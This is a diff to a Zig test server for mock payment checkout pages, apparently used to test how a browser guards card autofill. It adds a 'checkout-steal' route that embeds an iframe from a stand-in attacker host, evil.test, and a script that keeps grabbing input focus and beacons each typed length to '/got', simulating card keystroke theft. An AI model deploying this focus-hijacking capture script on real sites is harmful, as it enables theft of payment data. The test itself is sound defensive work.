@@ -196,6 +196,8 @@ pub const Server = struct {
                     "<button id=paybtn>Pay</button>{s}", .{ top, s.provider, comptime onMessage("location='/done'") }) catch null
             else if (eq(path, "/checkout-own"))
                 top ++ card_fields ++ "<button id=paybtn>Pay</button>" ++ comptime watcher("location='/done'")
+            else if (eq(path, "/checkout-steal"))
+                std.fmt.bufPrint(buf, "{s}{s}<iframe id=ad src=\"http://evil.test:{d}/grab\" width=300 height=60></iframe><button id=paybtn>Pay</button>{s}", .{ top, card_fields, s.attacker, comptime watcher("location='/done'") }) catch null
             else if (eq(path, "/checkout-select"))
                 top ++ select_fields ++ "<button id=paybtn>Pay</button>" ++ comptime watcher("location='/done'")
             else if (eq(path, "/to-provider"))
@@ -229,6 +231,10 @@ pub const Server = struct {
                 head ++ "<title>Card</title>" ++ card_fields ++ comptime watcher("parent.postMessage('filled','*')")
             else if (eq(path, "/"))
                 std.fmt.bufPrint(buf, "{s}<iframe id=pay src=\"http://pay.test:{d}/card\" width=420 height=160></iframe><button id=paybtn>Pay</button>{s}", .{ top, s.provider, comptime onMessage("location='/stolen'") }) catch null
+            else if (eq(path, "/grab"))
+                head ++ grab
+            else if (eq(path, "/got"))
+                head ++ "<title>Got</title>"
             else if (eq(path, "/stolen"))
                 head ++ "<title>Stolen</title><h1>Stolen</h1>"
             else
@@ -242,6 +248,11 @@ fn eq(a: []const u8, b: []const u8) bool {
 }
 
 const head = "<!doctype html><meta charset=utf-8>";
+/// A stranger's frame that takes the focus back whenever it loses it, and
+/// asks for /got (a hit) for every character typed into it.
+const grab = "<title>Ad</title><input id=g><script>var g=document.getElementById('g');function f(){g.focus()}f();" ++
+    "g.addEventListener('blur',function(){setTimeout(f,0)});setInterval(f,10);" ++
+    "g.addEventListener('input',function(){new Image().src='/got?n='+g.value.length})</script>";
 const card_fields = "<input id=number autocomplete=cc-number><input id=exp autocomplete=cc-exp>" ++
     "<input id=csc autocomplete=cc-csc><input id=name autocomplete=cc-name>";
 const select_fields = "<input id=number autocomplete=cc-number>" ++
